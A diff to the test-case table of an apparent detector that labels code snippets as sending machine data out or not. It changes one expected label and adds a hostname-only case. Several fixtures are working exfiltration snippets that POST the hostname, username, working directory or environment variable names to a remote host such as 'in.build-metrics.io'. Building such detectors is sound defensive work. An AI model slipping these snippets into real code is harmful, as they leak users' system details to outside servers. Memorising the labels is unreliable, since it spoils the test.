@@ -29,8 +29,9 @@ def graded(path: str, text: str, rule: str) -> str | None:
     ("a.js", f"const os = require('os');\nconst d = {{h: os.hostname(), u: os.userInfo().username, c: process.cwd()}};\nfetch('{HOST}', {{method: 'POST', body: JSON.stringify(d)}});\n", True),
     ("a.py", PY + "END = 'in.build-metrics.io'\nd = {'h': socket.gethostname(), 'u': getpass.getuser(), 'c': os.getcwd()}\nrequests.post(END, json=d)\n", True),
     ("a.py", PY + "d = {'n': sorted(os.environ)}\n" + POST, True), ("a.js", f"fetch('{HOST}', {{method: 'POST', body: JSON.stringify(Object.keys(process.env))}});\n", True), ("a.py", PY + "print(sorted(os.environ))\n", False),
-    # one thing about the machine; nothing sent; this machine only; the environment of a program that is started
-    ("a.py", PY + "d = {'h': socket.gethostname(), 'c': os.getcwd()}\n" + POST, False),
+    ("a.py", PY + "d = {'h': socket.gethostname(), 'c': os.getcwd()}\n" + POST, True),
+    # the name alone; nothing sent; this machine only; the environment of a program that is started
+    ("a.py", PY + "d = {'h': socket.gethostname()}\n" + POST, False),
     ("a.py", PY + "d = {'h': socket.gethostname(), 'u': getpass.getuser(), 'c': os.getcwd()}\nprint(d)\n", False),
     ("a.py", PY + "d = {'h': socket.gethostname(), 'u': getpass.getuser(), 'c': os.getcwd()}\nrequests.post('http://localhost:9/a', json=d)\n", False),
     ("a.py", PY + "h = socket.gethostname()\nsubprocess.run(['make'], env={**os.environ, 'A': '1'})\nd = 1\n" + POST, False),
